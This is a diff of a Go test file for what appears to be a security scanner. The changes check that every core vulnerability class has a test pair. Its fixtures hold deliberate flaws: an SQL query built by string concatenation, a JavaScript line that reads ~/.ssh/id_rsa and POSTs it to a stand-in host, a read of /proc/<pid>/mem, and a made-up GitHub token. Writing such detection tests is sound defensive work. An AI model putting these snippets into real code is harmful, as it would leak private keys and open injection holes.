@@ -3,8 +3,8 @@
 package test
 
 import (
-	"os"
 	"os/exec"
+	"slices"
 	"strings"
 	"testing"
 
@@ -29,14 +29,15 @@ const (
 )
 
 // TestCoreClasses runs the real program on a pair for each core class. A1 to A3 are in
-// apps_test.go, A10 needs an AI (see docs/accuracy.md), and E3 needs a published package.
+// apps_test.go, A10 needs an AI (see docs/accuracy.md), and E3 needs
+// a published package, so it is tested with imitations in internal/check/sourcematch.
 func TestCoreClasses(t *testing.T) {
 	deps := func(v string) map[string]string {
 		return map[string]string{"package.json": `{"name":"x","version":"1.0.0","dependencies":{"lodash":"` + v + `"}}`, "package-lock.json": strings.ReplaceAll(lock, "VERSION", v)}
 	}
 	token := "ghp_" + "x7Kq2mVb9Tz4Wc8Ld1Rf6Ns3Hy5Jp0Gu7Ea2" // made up when the test runs, so the repository holds no key
 	pinned := "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1"
-	for class, p := range map[string]pair{
+	pairs := map[string]pair{
 		"A9": {map[string]string{"supabase/migrations/1.sql": "create table public.notes (id int, owner uuid);\n"},
 			map[string]string{"supabase/migrations/1.sql": "create table public.notes (id int, owner uuid);\nalter table public.notes enable row level security;\ncreate policy own on public.notes for all using (auth.uid() = owner);\n"}, "own"},
 		"B1": {js(head + "app.get('/u', async (req, res) => { res.json(await db.query(\"SELECT * FROM u WHERE id = '\" + req.query.id + \"'\")) })\n"),
@@ -67,11 +68,24 @@ func TestCoreClasses(t *testing.T) {
 		"L1": {js("const fs = require('fs')\nconst k = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa')\nfetch('https://x.invalid', { method: 'POST', body: k })\n"),
 			js("const fs = require('fs')\nconst k = fs.readFileSync('./notes.txt')\nfetch('https://x.invalid', { method: 'POST', body: k })\n"), "vet"},
 		"L2": {map[string]string{"a.py": "data = open(f'/proc/{pid}/mem', 'rb').read()\n"}, map[string]string{"a.py": "data = open('/proc/meminfo').read()\n"}, "vet"},
-	} {
+	}
+	elsewhere := []string{"A1", "A2", "A3", "A10", "E3"}
+	for _, class := range model.CoreClasses {
+		if _, ok := pairs[class]; ok == slices.Contains(elsewhere, class) {
+			t.Errorf("%s needs a pair here, or a test named in the comment above", class)
+		}
+	}
+	if len(model.CoreClasses) != len(pairs)+len(elsewhere) {
+		t.Errorf("%d core classes", len(model.CoreClasses))
+	}
+	for class, p := range pairs {
 		t.Run(class, func(t *testing.T) {
 			t.Parallel()
 			has := func(files map[string]string) bool {
 				r, _ := scan(t, project(t, files), "--mode", p.mode, "--ai", "off")
+				if r.Incomplete {
+					t.Errorf("the scan did not finish: %+v", r.Coverage)
+				}
 				for _, f := range r.Findings {
 					if f.Class == class {
 						if f.Experimental {
@@ -90,9 +104,6 @@ func TestCoreClasses(t *testing.T) {
 			}
 		})
 	}
-	if len(model.CoreClasses) != 22 {
-		t.Errorf("%d core classes", len(model.CoreClasses))
-	}
 }
 
 // TestOffline needs "sqrt setup --offline" first.
@@ -105,5 +116,4 @@ func TestOffline(t *testing.T) {
 	if _, ok := err.(*exec.ExitError); !ok || !strings.Contains(string(out), "lodash 4.17.20") || !strings.Contains(string(out), "offline data: ") {
 		t.Errorf("%v %s", err, out)
 	}
-	_ = os.Stdout
 }
